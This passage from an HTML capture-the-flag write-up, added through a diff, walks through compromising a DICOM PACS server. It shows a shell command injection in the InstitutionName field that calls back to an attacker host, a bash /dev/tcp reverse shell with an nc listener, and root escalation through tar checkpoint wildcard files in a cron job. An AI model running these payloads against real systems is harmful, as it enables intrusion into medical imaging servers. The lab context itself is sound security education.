+ds.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">StudyInstanceUID</span> <span style="color: #ffffff;">=</span> generate_uid()
+ds.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">SeriesInstanceUID</span> <span style="color: #ffffff;">=</span> generate_uid()
+
+ds.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">InstitutionName</span> <span style="color: #ffffff;">=</span> f<span style="color: var(--clr-string); background-color: var(--bg-string);">"x;curl -s http://</span>{ATTACKER_IP}<span style="color: var(--clr-string); background-color: var(--bg-string);">:8000/HIT_InstitutionName;"</span>
+ds.save_as(<span style="color: var(--clr-string); background-color: var(--bg-string);">"inj.dcm"</span>, write_like_original<span style="color: #ffffff;">=</span><span style="color: var(--clr-constant); background-color: var(--bg-constant);">False</span>)
+</code></pre>
+</div></div>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_99e2ffcaad3f465db1d59f41161e0c4f>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_99e2ffcaad3f465db1d59f41161e0c4f=document.querySelector('button[name=btn_99e2ffcaad3f465db1d59f41161e0c4f]');
+copyBtnbtn_99e2ffcaad3f465db1d59f41161e0c4f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`python3 -m http.server 8000        # listener\nstorescu -aec CCPACS7QK2XM4RT9 -aet PWNSCU <target-ip> 11112 inj.dcm\n`);copyBtnbtn_99e2ffcaad3f465db1d59f41161e0c4f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_99e2ffcaad3f465db1d59f41161e0c4f.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code>python3 -m http.server 8000        <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">listener
+</span>storescu -aec CCPACS7QK2XM4RT9 -aet PWNSCU &lt;target-ip&gt; 11112 inj.dcm
+</code></pre>
+</div></div>
+<p>
+Listener received the callback hit - confirmed unsanitized shell execution of the field value.
+</p>
+
+<p>
+Note: each push needs a fresh <code>SOPInstanceUID=/=StudyInstanceUID=/=SeriesInstanceUID</code>
+(<code>generate_uid()</code>) or the PACS silently rejects/ignores the duplicate.
+</p>
+</div>
+</div>
+<div id="outline-container-orgedc7a4d" class="outline-4">
+<h4 id="orgedc7a4d">Exploitation - reverse shell</h4>
+<div class="outline-text-4" id="text-orgedc7a4d">
+<p>
+Same field, swapped payload, both well under the 64-char VR limit:
+</p>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>PYTHON</span><button class='copyBtn' name=btn_a6d4afa57a3b4be6a6824f28a66b811a>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_a6d4afa57a3b4be6a6824f28a66b811a=document.querySelector('button[name=btn_a6d4afa57a3b4be6a6824f28a66b811a]');
+copyBtnbtn_a6d4afa57a3b4be6a6824f28a66b811a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`ds.InstitutionName = f\"x;bash -c 'bash -i >& /dev/tcp/{ATTACKER_IP}/4444 0>&1';\"\n`);copyBtnbtn_a6d4afa57a3b4be6a6824f28a66b811a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a6d4afa57a3b4be6a6824f28a66b811a.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-python"><code>ds.<span style="color: var(--clr-variable); background-color: var(--bg-variable);">InstitutionName</span> <span style="color: #ffffff;">=</span> f<span style="color: var(--clr-string); background-color: var(--bg-string);">"x;bash -c 'bash -i &gt;&amp; /dev/tcp/</span>{ATTACKER_IP}<span style="color: var(--clr-string); background-color: var(--bg-string);">/4444 0&gt;&amp;1';"</span>
+</code></pre>
+</div></div>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9a3cd1d8df4948d780d61596efff4d3d>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_9a3cd1d8df4948d780d61596efff4d3d=document.querySelector('button[name=btn_9a3cd1d8df4948d780d61596efff4d3d]');
+copyBtnbtn_9a3cd1d8df4948d780d61596efff4d3d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`nc -lvnp 4444\nstorescu -aec CCPACS7QK2XM4RT9 -aet PWNSCU <target-ip> 11112 inj2.dcm\n`);copyBtnbtn_9a3cd1d8df4948d780d61596efff4d3d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9a3cd1d8df4948d780d61596efff4d3d.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code>nc -lvnp 4444
+storescu -aec CCPACS7QK2XM4RT9 -aet PWNSCU &lt;target-ip&gt; 11112 inj2.dcm
+</code></pre>
+</div></div>
+
+<p>
+<b>Result: shell caught on the <code>nc</code> listener - initial foothold obtained.</b>
+</p>
+</div>
+</div>
+</div>
+<div id="outline-container-orge891c32" class="outline-3">
+<h3 id="orge891c32">Phase 4 - Privilege Escalation (root)</h3>
+<div class="outline-text-3" id="text-orge891c32">
+</div>
+<div id="outline-container-org101cf8f" class="outline-4">
+<h4 id="org101cf8f">Vulnerability</h4>
+<div class="outline-text-4" id="text-org101cf8f">
+<p>
+Root-owned cron job, world-writable archive directory:
+</p>
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_83c5d368193841e6b03f31f44b3af034>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_83c5d368193841e6b03f31f44b3af034=document.querySelector('button[name=btn_83c5d368193841e6b03f31f44b3af034]');
+copyBtnbtn_83c5d368193841e6b03f31f44b3af034.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`cat /etc/cron.d/orthanc-backup\n# */5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh >/dev/null 2>&1\n\ncat /opt/cypher-imaging/bin/backup-archive.sh\n# cd /var/lib/orthanc/archive && tar czf /var/backups/orthanc-archive.tgz *\n`);copyBtnbtn_83c5d368193841e6b03f31f44b3af034.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_83c5d368193841e6b03f31f44b3af034.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code>cat /etc/cron.d/orthanc-backup
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">*/5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh &gt;/dev/null 2&gt;&amp;1
+</span>
+cat /opt/cypher-imaging/bin/backup-archive.sh
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">cd /var/lib/orthanc/archive &amp;&amp; tar czf /var/backups/orthanc-archive.tgz *</span>
+</code></pre>
+</div></div>
+<p>
+<code>tar</code> invoked with an unglob'd <code>*</code> over a directory the <code>orthanc</code> user can write to - classic
+GTFOBins wildcard/checkpoint injection, running as root every 5 minutes.
+</p>
+</div>
+</div>
+<div id="outline-container-org1867d9e" class="outline-4">
+<h4 id="org1867d9e">Exploitation</h4>
+<div class="outline-text-4" id="text-org1867d9e">
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_65331d51fe0441498c45c87c7c23da35>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_65331d51fe0441498c45c87c7c23da35=document.querySelector('button[name=btn_65331d51fe0441498c45c87c7c23da35]');
+copyBtnbtn_65331d51fe0441498c45c87c7c23da35.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`cd /var/lib/orthanc/archive\n\ncat > shell.sh <<'SH'\n#!/bin/bash\ncp /bin/bash /tmp/rootbash\nchmod +s /tmp/rootbash\nSH\nchmod +x shell.sh\n\ntouch -- \"--checkpoint=1\"\ntouch -- \"--checkpoint-action=exec=sh shell.sh\"\n`);copyBtnbtn_65331d51fe0441498c45c87c7c23da35.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_65331d51fe0441498c45c87c7c23da35.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">cd</span> /var/lib/orthanc/archive
+
+cat &gt; shell.sh &lt;&lt;<span style="color: var(--clr-string); background-color: var(--bg-string);">'SH'</span><span style="color: #2fafff;">
+#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash
+SH
+</span>chmod +x shell.sh
+
+touch -- <span style="color: var(--clr-string); background-color: var(--bg-string);">"--checkpoint=1"</span>
+touch -- <span style="color: var(--clr-string); background-color: var(--bg-string);">"--checkpoint-action=exec=sh shell.sh"</span>
+</code></pre>
+</div></div>
+<p>
+Waited for the cron job to fire (up to 5 min). <code>tar</code>'s glob expansion picked up the two
+dash-prefixed filenames as flags, ran <code>shell.sh</code> as root, and dropped a SUID <code>bash</code> copy.
+</p>
+
+<div class='org-src-wrapper'>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f37ae389d483462a966ab00f75f367f8>&#10697;</button>
+<script type='text/javascript'>
+var copyBtnbtn_f37ae389d483462a966ab00f75f367f8=document.querySelector('button[name=btn_f37ae389d483462a966ab00f75f367f8]');
+copyBtnbtn_f37ae389d483462a966ab00f75f367f8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`/tmp/rootbash -p\n`);copyBtnbtn_f37ae389d483462a966ab00f75f367f8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f37ae389d483462a966ab00f75f367f8.innerHTML = '&#10697;'}, 3000);
+});
+</script>
+</div><div class="org-src-container">
+<pre class="src src-shell"><code>/tmp/rootbash -p
+</code></pre>
+</div></div>
+
+<p>
+<b>Result: root shell obtained. Room complete - user flag and root flag captured.</b>
+</p>
+</div>
+</div>
+</div>
+<div id="outline-container-orgd47d824" class="outline-3">
+<h3 id="orgd47d824">Summary of the full chain</h3>
+<div class="outline-text-3" id="text-orgd47d824">
+<ol class="org-ol">
+<li>OSINT (forum + activity-tracker posts) -&gt; cracked RidgeRunner<sub>84</sub> / Ben Dit's reused password
+(<code>Cherrypie1991</code>), confirmed across Town Cryer and PeakBook.</li>
+<li>A PeakBook screenshot leaked the PACS/DICOM config (AE title, port).</li>
+<li>DICOM <code>InstitutionName</code> metadata field was passed unsanitized into a shell command by the
+PACS server - command injection, escalated to a reverse shell as <code>orthanc</code>.</li>
+<li>A root cron job tarring a world-writable directory with an unglob'd <code>*</code> allowed a classic
+tar checkpoint/wildcard injection - privilege escalation to root.</li>
+</ol>
+</div>
 </div>
 </div>
 </div>
